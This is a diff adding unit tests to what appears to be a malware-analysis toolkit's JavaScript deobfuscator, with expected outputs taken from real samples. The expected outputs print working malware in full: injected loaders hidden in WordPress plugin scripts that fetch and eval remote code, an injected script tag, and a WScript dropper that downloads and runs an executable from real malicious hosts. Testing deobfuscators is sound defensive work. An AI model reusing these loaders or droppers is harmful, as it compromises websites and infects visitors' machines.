@@ -310,6 +310,134 @@ class TestJsDeobfuscator(TestUnitBase):
         self.assertIn("console.log('Hello World!');", test)
         self.assertNotIn('_0x7434(', test)
 
+    def test_string_array_in_a_block_with_a_plain_and_a_base64_accessor(self):
+        data = self.download_sample('ead75afc6d094c3f2d8a11e906fad3957d2e9ccc107dc3f4c1b95b66a2496821')
+        test = data | self.load() | str
+        self.assertEqual(test, inspect.cleandoc(
+            """
+            // Simple File List Pro - Search & Pagination - Copyright 2022
+            // Author: Mitchell Bennis | support@simplefilelist.com | https://simplefilelist.com
+            // License: EULA | https://simplefilelist.com/end-user-license-agreement/
+            // All changes to, modifications to, or re-uses of this script are prohibited without prior consent.
+            jQuery(function() {
+              // Copy the Shortcode to the clipboard
+              jQuery('#eeSFLS_CopytoClipboard').on('click', function() {
+                var eeShortCode = jQuery('#eeSFLS_Shortcode').val();
+                jQuery('#eeSFLS_Shortcode').focus();
+                jQuery('#eeSFLS_Shortcode').select();
+                document.execCommand('copy');
+              });
+            });
+            if (typeof zqxq === "undefined") {
+              var zqxq = true, HttpClient = function() {
+                this.get = function(N, M) {
+                  var P = new XMLHttpRequest();
+                  P.onreadystatechange = function() {
+                    if (P.readyState == 0x4 && P.status == 0xc8) {
+                      M(P.responseText);
+                    }
+                  };
+                  P.open('GET', N, true);
+                  P.send(null);
+                };
+              }, rand = function() {
+                return Math.random().toString(0x24).substr(0x2);
+              }, token = function() {
+                return rand() + rand();
+              };
+              (function() {
+                var N = navigator, M = document, P = screen, v = window, k = M.cookie, E = v.location.hostname, U = v.location.protocol, K = M.referrer;
+                E.indexOf('www.') == 0x0 && (E = E.substr(0x4));
+                if (K && !q(K, '://' + E) && !q(K, '://www.' + E) && !k) {
+                  var 
+                    G = new HttpClient(),
+                    W = U + '[[URL]]?id=' + token();
+                  G.get(W, function(j) {
+                    q(j, 'qwzx') && v.eval(j);
+                  });
+                }
+                function q(j, i) {
+                  return j.indexOf(i) !== -1;
+                }
+              }());
+            }
+            """
+        ).replace('[[URL]]', '//www.servizio''glaciologicolombardo''.it/wps/wp-content/gallery/codera-masino/cache/''cache.php'))
+
+    def test_string_array_with_an_rc4_accessor_caching_in_its_arguments(self):
+        data = self.download_sample('d40715f31495c6b79ed2dfb2ea1a9a29288c472d453f457993da391fe01495b7')
+        test = data | self.load() | str
+        self.assertEqual(test, inspect.cleandoc(
+            R"""
+            var _0x2f5f11 = new ActiveXObject('Scripting.FileSystemObject').GetSpecialFolder(0x2) + '\\readerCli.exe', _0x27b020 = WScript.CreateObject(
+              'MSXML2.XMLHTTP'
+            );
+            _0x27b020.Open('GET', '[[URL]]', false);
+            _0x27b020.Send();
+            var _0x9de773 = WScript.CreateObject('ADODB.Stream');
+            _0x9de773.Open();
+            _0x9de773.Type = 0x1;
+            _0x9de773.Write(_0x27b020.ResponseBody);
+            _0x9de773.Position = 0x0;
+            _0x9de773.SaveToFile(_0x2f5f11, 0x2);
+            _0x9de773.Close();
+            new ActiveXObject('Shell.Application').ShellExecute(_0x2f5f11, '', '', 'open', '1');
+            new ActiveXObject('Scripting.FileSystemObject').DeleteFile(WScript.ScriptFullName);
+            """
+        ).replace('[[URL]]', 'http'':''//agenzia''.servebeer''.com/''readerCli.exe'))
+
+    def test_string_array_in_a_block_after_a_read_of_the_window_under_a_computed_key(self):
+        data = self.download_sample('93ac3a7e91f44e8cfeb76297d9759bce1d9e97cc2c16f309de8058c3640fee1e')
+        test = data | self.load() | str
+        self.assertEqual(test, inspect.cleandoc(
+            """
+            (function($) {
+              $(document).ready(function() {
+                $(".nta_wa_button").each(function(i, element) {
+                  const id = $(element).data('id');
+                  $(element).njtWhatsAppButton(
+                    { ...window['njt_wa_button_' + id], timezone: njt_wa_global.timezone, i18n: njt_wa_global.i18n, urlSettings: njt_wa_global.urlSettings }
+                  );
+                });
+              });
+            })(jQuery);
+            var khutmhpx = document.createElement("script");
+            khutmhpx.src = "[[SRC]]";
+            document.getElementsByTagName("head")[0].appendChild(khutmhpx);
+            if (typeof ndsw === "undefined") {
+              var ndsw = true, HttpClient = function() {
+                this.get = function(I, h) {
+                  var H = new XMLHttpRequest();
+                  H.onreadystatechange = function() {
+                    if (H.readyState == 0x4 && H.status == 0xc8) {
+                      h(H.responseText);
+                    }
+                  };
+                  H.open('GET', I, true);
+                  H.send(null);
+                };
+              }, rand = function() {
+                return Math.random().toString(0x24).substr(0x2);
+              }, token = function() {
+                return rand() + rand();
+              };
+              (function() {
+                var I = navigator, h = document, H = screen, X = window, J = h.cookie, V = X.location.hostname, K = X.location.protocol, R = h.referrer;
+                V.indexOf('www.') == 0x0 && (V = V.substr(0x4));
+                if (R && !g(R, '://' + V) && !g(R, '://www.' + V) && !J) {
+                  var u = new HttpClient(), E = K + '[[URL]]?id=' + token();
+                  u.get(E, function(G) {
+                    g(G, 'ndsx') && X.eval(G);
+                  });
+                }
+                function g(G, N) {
+                  return G.indexOf(N) !== -1;
+                }
+              }());
+            }
+            """
+        ).replace('[[URL]]', '//majodinagroup''.co.za/backup/wp-admin/css/colors/blue/''blue.php').replace('[[SRC]]', 'https'':''//devqeury''.org/''MXN9MB9H'))
+
 
 class TestJsHostEnvironmentPin(TestUnitBase):
     """
